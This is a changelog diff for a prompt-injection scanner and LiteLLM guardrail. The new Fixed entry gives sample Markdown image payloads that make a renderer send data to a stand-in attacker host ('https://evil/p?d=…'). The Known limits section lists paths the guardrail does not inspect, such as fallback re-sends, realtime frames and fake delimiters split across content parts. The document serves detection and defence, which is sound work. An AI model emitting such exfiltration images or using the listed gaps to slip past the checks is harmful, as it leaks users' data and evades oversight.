@@ -17,6 +17,9 @@ All notable changes are recorded here. The format follows [Keep a Changelog](htt
 ### Changed
 - Injection scanner: GitHub's own Actions status badge link (`.../actions/workflows/<f>/badge.svg?branch=...`) is no longer an `exfil_markdown` hit; look-alike hosts and other badge services still are.
 
+### Fixed
+- `InjectionScanner`: the `exfil_markdown` signal now flags three Markdown image forms that still make a renderer fetch an attacker URL with a query: an image whose alt text holds brackets or another image (`![x ![b](u) y](https://evil/p?d=…)`), an angle-bracket or space-led destination (`![x](<https://evil/p?d=…>)`), and a reference-style image (`![x][r]` or `![r]` with `[r]: https://evil/p?d=…`). The reference check does not match labels, so text with any image reference and an unrelated reference definition that has a query is flagged too.
+
 ### Known limits (LiteLLM guardrail)
 - Credential header values and a top-level `api_key` are not checked; DLP is pattern-based; routes LiteLLM runs no guardrail hooks for are closed only by `general_settings.allowed_routes`; provider headers on streamed answers are not checked. See docs/LITELLM.md.
 - The final-body gate sees only bodies passed to `pre_call`. Providers that send without it (`CustomLLM`) are caught by the tripwire only after the send. Not seen by either: re-sends after a provider error without a new `pre_call`, `stream` set after `pre_call`, a Router fallback sent without `pre_call` after a checked first attempt, realtime and WebSocket frames, the MCP handler, raw and multipart pass-through. In chat-template prompts, a fake delimiter split across two content parts is not caught by the gate.
